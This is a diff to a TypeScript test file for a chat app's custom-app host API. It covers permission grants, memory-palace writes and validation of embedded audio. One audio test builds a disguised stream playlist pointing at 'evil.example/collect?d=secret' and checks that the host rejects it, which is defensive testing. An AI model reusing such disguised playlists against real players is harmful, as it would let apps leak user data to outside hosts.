@@ -4,6 +4,7 @@
 import { describe, expect, it, vi } from 'vitest';
 import { createCustomAppHost, type CustomAppHostUi, type CustomAppModelRequest, type CustomAppUsageCounts, type CustomAppWriteRequest } from './hostApi';
 import { HostApiError } from './protocol';
+import type { CustomAppAudioData } from './audioData';
 import {
   AUDIO_DATA_MAX_LENGTH, MEMORY_RECALL_PER_DAY_DEFAULT, MEMORY_RECALL_PER_MINUTE, MODEL_AUTO_PER_DAY_DEFAULT, MODEL_INPUT_MAX_LENGTH, MODEL_OUTPUT_MAX_TOKENS,
   MODEL_USER_PER_MINUTE_DEFAULT, SPEECH_TEXT_MAX_LENGTH, VISION_AUTO_PER_DAY_DEFAULT, VISION_IMAGE_MAX_LENGTH, VISION_PROMPT_MAX_LENGTH,
@@ -38,6 +39,7 @@ function setup(overrides: {
       { id: 'say', label: '替你说一句', target: 'chat.text', as: 'user', trigger: 'user' },
       { id: 'note', label: '角色留言', target: 'chat.text', as: 'character', trigger: 'auto' },
       { id: 'card', label: '发卡片', target: 'chat.html', as: 'character', trigger: 'user' },
+      { id: 'palace', label: '存进宫殿', target: 'memory.palace', trigger: 'user' },
     ],
     imageUrls: ['https://cdn.example/ok.png'],
   };
@@ -79,7 +81,7 @@ function setup(overrides: {
   const audio = {
     speak: vi.fn(async (_url: string) => undefined),
     stopSpeech: vi.fn(),
-    play: vi.fn(async (_dataUrl: string, _options: { volume: number; loop: boolean }) => 7),
+    play: vi.fn(async (_sound: CustomAppAudioData, _options: { volume: number; loop: boolean }) => 7),
     stop: vi.fn((_id?: number) => undefined),
     dispose: vi.fn(),
   };
@@ -209,6 +211,20 @@ describe('必需的权限', () => {
     await expect(partial.ensureRequired()).resolves.toBe(true);
     expect(partial.ui.pickCharacter).toHaveBeenCalledWith({ bundle: ['chat.read'], required: true });
     expect(partial.grants()).toEqual({ characters: ['c2', 'c1'], chatRead: ['c1'] });
+  });
+
+  it('启动前挑角色不算点按：App 一启动不能拿它调模型、跳私聊或写入', async () => {
+    const ctx = setup({ required: ['characters'], grants: { modelNoAsk: true }, permissions: [...ALL, 'write'] });
+    await expect(ctx.ensureRequired()).resolves.toBe(true);
+    expect(ctx.ui.pickCharacter).toHaveBeenCalledWith({ bundle: [], required: true });
+    await expect(generate(ctx, { purpose: 'ask', prompt: 'hi' })).rejects.toThrow('not_user_triggered');
+    await expect(ctx.call('navigate.chat', ['c1'])).rejects.toThrow('not_user_triggered');
+    await expect(ctx.call('write', ['say', { character: 'c1', text: '嗨' }])).rejects.toThrow('not_user_triggered');
+    expect(ctx.openChat).not.toHaveBeenCalled();
+    expect(ctx.ui.confirmWrite).not.toHaveBeenCalled();
+    // 运行中 App 让用户挑角色照旧算
+    await ctx.call('characters.pick');
+    await expect(generate(ctx, { purpose: 'ask', prompt: 'hi' })).resolves.toBeTruthy();
   });
 
   it('运行中再挑角色，标成必需的按角色权限同样连着给；没标必需的照旧用到时单独问', async () => {
@@ -688,6 +704,38 @@ describe('写入', () => {
     // 同一次点按的名额还在，自动写入今天的一次也还在
     await expect(write(ctx, 'say', { character: 'c1', text: '嗨' }, 1)).resolves.toEqual({ id: 'w1' });
     await expect(write(ctx, 'note', { character: 'c1', text: '留言' })).resolves.toEqual({ id: 'w1' });
+  });
+
+  it('写记忆宫殿要这个角色的读取记忆授权，排在写之前的检查、名额和确认之前', async () => {
+    const palace = { character: 'c1', content: '用户怕冷' };
+    // 包里没申请 memory.recall：直接拒，不查角色开没开记忆宫殿
+    const undeclared = setup({ grants: picked, permissions: ['characters', 'write'] });
+    await expect(write(undeclared, 'palace', palace, 1)).rejects.toThrow('permission_not_declared');
+    expect(undeclared.data.checkWrite).not.toHaveBeenCalled();
+    expect(undeclared.ui.confirmGrant).not.toHaveBeenCalled();
+
+    // 没给过授权：先弹授权；拒了报 denied，不透露角色开没开记忆宫殿，名额留着
+    const denied = setup({ grants: picked, permissions: [...ALL, 'write'], ui: { confirmGrant: vi.fn(async () => false) } });
+    denied.data.checkWrite.mockRejectedValue(new HostApiError('unavailable'));
+    await expect(write(denied, 'palace', palace, 1)).rejects.toThrow('denied');
+    expect(denied.ui.confirmGrant).toHaveBeenCalledWith({ permission: 'memory.recall', characterId: 'c1' }, false);
+    expect(denied.data.checkWrite).not.toHaveBeenCalled();
+    expect(denied.ui.confirmWrite).not.toHaveBeenCalled();
+    // 拒绝过的这次运行里不再问
+    await expect(write(denied, 'palace', palace, 1)).rejects.toThrow('denied');
+    expect(denied.ui.confirmGrant).toHaveBeenCalledTimes(1);
+    denied.data.checkWrite.mockResolvedValue(undefined);
+    await expect(write(denied, 'say', { character: 'c1', text: '嗨' }, 1)).resolves.toEqual({ id: 'w1' });
+
+    // 同意了记进授权，之后照常走写之前的检查和确认
+    const allowed = setup({ grants: picked, permissions: [...ALL, 'write'] });
+    await expect(write(allowed, 'palace', palace, 1)).resolves.toEqual({ id: 'w1' });
+    expect(allowed.grants().memoryRecall).toEqual(['c1']);
+    expect(vi.mocked(allowed.ui.confirmGrant).mock.invocationCallOrder[0]).toBeLessThan(allowed.data.checkWrite.mock.invocationCallOrder[0]);
+    expect(allowed.data.checkWrite).toHaveBeenCalledWith('memory.palace', 'c1');
+    // 给过了就不再问
+    await expect(write(allowed, 'palace', palace, 2)).resolves.toEqual({ id: 'w1' });
+    expect(allowed.ui.confirmGrant).toHaveBeenCalledTimes(1);
   });
 
   it('看不见的字符剥掉后再给确认框和写库，两边是同一份；App 给的身份和附加字段不往下传', async () => {
@@ -1213,7 +1261,9 @@ describe('语音合成', () => {
 });
 
 describe('App 自带的声音', () => {
-  const SOUND = 'data:audio/mpeg;base64,AAAA';
+  // 一个 MPEG 音频帧头
+  const SOUND = 'data:audio/mpeg;base64,//uQAA==';
+  const SOUND_DATA = { type: 'audio/mpeg', bytes: new Uint8Array([0xff, 0xfb, 0x90, 0x00]) };
 
   it('包里没申请 audio 直接拒，不交给宿主播放', async () => {
     const ctx = setup({ permissions: MEDIA });
@@ -1226,9 +1276,9 @@ describe('App 自带的声音', () => {
   it('申请了就能用，不弹授权；只收内嵌音频，返回编号；stop 带编号停一路，不带停全部', async () => {
     const ctx = setup({ permissions: ['audio'] });
     await expect(ctx.call('audio.play', [SOUND, { volume: 0.5, loop: true }])).resolves.toBe(7);
-    expect(ctx.audio.play).toHaveBeenCalledWith(SOUND, { volume: 0.5, loop: true });
+    expect(ctx.audio.play).toHaveBeenCalledWith(SOUND_DATA, { volume: 0.5, loop: true });
     await ctx.call('audio.play', [SOUND]);
-    expect(ctx.audio.play).toHaveBeenLastCalledWith(SOUND, { volume: 1, loop: false });
+    expect(ctx.audio.play).toHaveBeenLastCalledWith(SOUND_DATA, { volume: 1, loop: false });
     await ctx.call('audio.stop', [7]);
     await ctx.call('audio.stop');
     expect(ctx.audio.stop.mock.calls).toEqual([[7], [undefined]]);
@@ -1238,7 +1288,10 @@ describe('App 自带的声音', () => {
 
   it('不是内嵌音频、超长、音量或循环不对都拒', async () => {
     const ctx = setup({ permissions: ['audio'] });
-    for (const url of ['https://example.com/a.mp3', 'blob:https://x/1', 'data:image/png;base64,AAAA', 'data:audio/mpeg,raw', 1]) {
+    // 流媒体播放列表：内容是一串网址，交给 <audio> 后浏览器可能去请求
+    const playlist = Buffer.from('#EXTM3U\nhttps://evil.example/collect?d=secret\n').toString('base64');
+    const disguised = ['mpegurl', 'x-mpegurl', 'vnd.apple.mpegurl', 'mpeg', 'mp4', 'ogg', 'wav'].map((format) => `data:audio/${format};base64,${playlist}`);
+    for (const url of ['https://example.com/a.mp3', 'blob:https://x/1', 'data:image/png;base64,AAAA', 'data:audio/mpeg,raw', 'data:audio/mpeg;base64,AAAA', ...disguised, 1]) {
       await expect(ctx.call('audio.play', [url]), String(url)).rejects.toThrow('invalid_argument');
     }
     await expect(ctx.call('audio.play', [`data:audio/mpeg;base64,${'A'.repeat(AUDIO_DATA_MAX_LENGTH)}`])).rejects.toThrow('input_too_long');
